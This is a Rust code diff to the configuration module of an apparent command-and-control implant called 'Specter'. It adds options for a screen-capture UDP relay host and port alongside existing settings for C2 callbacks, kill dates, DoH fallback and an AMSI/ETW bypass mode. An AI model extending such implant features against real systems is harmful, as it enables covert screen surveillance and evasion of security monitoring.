@@ -95,6 +95,18 @@ pub struct SpecterConfig {
     /// 由 teamserver 以编译期环境变量 `SPECTER_AMSI_ETW` 烘焙；也可在运行时用
     /// `--amsi-etw` 或 `SPECTER_AMSI_ETW` 覆盖。默认 `none`，即不碰宿主进程。
     pub amsi_etw_mode: AmsiEtwMode,
+    /// 屏幕 UDP 中转端主机名覆盖值。
+    ///
+    /// 优先级低于 2590 启动载荷自带的主机名，高于回调 URL 的主机名。
+    /// `None` 表示按回调 URL 推断；由 teamserver 以 `SPECTER_SCREEN_UDP_HOST`
+    /// 烘焙，也可用 `--screen-udp-host` / `SPECTER_SCREEN_UDP_HOST` 覆盖。
+    pub screen_udp_host: Option<String>,
+    /// 屏幕 UDP 中转端端口覆盖值。
+    ///
+    /// `0` 表示「未指定」，此时同样先看 2590 载荷、再看缺省 2601。
+    /// 由 teamserver 以 `SPECTER_SCREEN_UDP_PORT` 烘焙，也可用
+    /// `--screen-udp-port` / `SPECTER_SCREEN_UDP_PORT` 覆盖。
+    pub screen_udp_port: u16,
 }
 
 impl SpecterConfig {
@@ -154,13 +166,16 @@ impl SpecterConfig {
             "  --doh-domain DOMAIN      C2 authoritative domain for DoH fallback\n",
             "  --doh-provider NAME      DoH resolver: cloudflare (default) or google\n",
             "  --amsi-etw MODE          AMSI/ETW bypass: patch or none (default none)\n",
+            "  --screen-udp-host HOST   Screen UDP relay host (default: callback host)\n",
+            "  --screen-udp-port N      Screen UDP relay port (0 = unset, default 2601)\n",
             "  -h, --help               Show this help text\n\n",
             "Environment:\n",
             "  SPECTER_CALLBACK_URL, SPECTER_INIT_SECRET, SPECTER_INIT_SECRET_VERSION,\n",
             "  SPECTER_LISTENER_PUB_KEY, SPECTER_USER_AGENT,\n",
             "  SPECTER_SLEEP_DELAY_MS, SPECTER_SLEEP_JITTER, SPECTER_KILL_DATE,\n",
             "  SPECTER_WORKING_HOURS, SPECTER_PINNED_CERT_PEM,\n",
-            "  SPECTER_DOH_DOMAIN, SPECTER_DOH_PROVIDER, SPECTER_AMSI_ETW\n",
+            "  SPECTER_DOH_DOMAIN, SPECTER_DOH_PROVIDER, SPECTER_AMSI_ETW,\n",
+            "  SPECTER_SCREEN_UDP_HOST, SPECTER_SCREEN_UDP_PORT\n",
         )
     }
 
@@ -216,6 +231,13 @@ impl SpecterConfig {
                 Some("SPECTER_AMSI_ETW") => {
                     let mode = parse_os_string(value, "SPECTER_AMSI_ETW")?;
                     self.amsi_etw_mode = parse_amsi_etw_mode(&mode, "SPECTER_AMSI_ETW")?;
+                }
+                Some("SPECTER_SCREEN_UDP_HOST") => {
+                    self.screen_udp_host = Some(parse_os_string(value, "SPECTER_SCREEN_UDP_HOST")?);
+                }
+                Some("SPECTER_SCREEN_UDP_PORT") => {
+                    let port: u16 = parse_os_value(&value, "SPECTER_SCREEN_UDP_PORT")?;
+                    self.screen_udp_port = port;
                 }
                 _ => {}
             }
@@ -282,6 +304,12 @@ impl SpecterConfig {
                 "--amsi-etw" => {
                     self.amsi_etw_mode = parse_amsi_etw_mode(&value, flag)?;
                 }
+                "--screen-udp-host" => {
+                    self.screen_udp_host = Some(value);
+                }
+                "--screen-udp-port" => {
+                    self.screen_udp_port = parse_string_value(&value, flag)?;
+                }
                 _ => return Err(SpecterError::Argument(format!("unknown argument {flag}"))),
             }
         }
@@ -334,6 +362,11 @@ impl Default for SpecterConfig {
                 .unwrap_or(DohProvider::Cloudflare),
             listener_pub_key: option_env!("SPECTER_LISTENER_PUB_KEY").map(str::to_string),
             amsi_etw_mode: parse_compile_env_amsi_etw(),
+            screen_udp_host: option_env!("SPECTER_SCREEN_UDP_HOST").map(str::to_string),
+            // 端口超出 u16 范围时当作未指定，避免静默截断到错误端口。
+            screen_udp_port: parse_compile_env_u32("SPECTER_SCREEN_UDP_PORT")
+                .and_then(|port| u16::try_from(port).ok())
+                .unwrap_or(0),
         }
     }
 }
@@ -350,6 +383,7 @@ fn parse_compile_env_u32(key: &str) -> Option<u32> {
     let raw = match key {
         "SPECTER_SLEEP_DELAY_MS" => option_env!("SPECTER_SLEEP_DELAY_MS"),
         "SPECTER_SLEEP_JITTER" => option_env!("SPECTER_SLEEP_JITTER"),
+        "SPECTER_SCREEN_UDP_PORT" => option_env!("SPECTER_SCREEN_UDP_PORT"),
         _ => None,
     };
     raw.and_then(|v| if v.is_empty() { None } else { v.parse::<u32>().ok() })
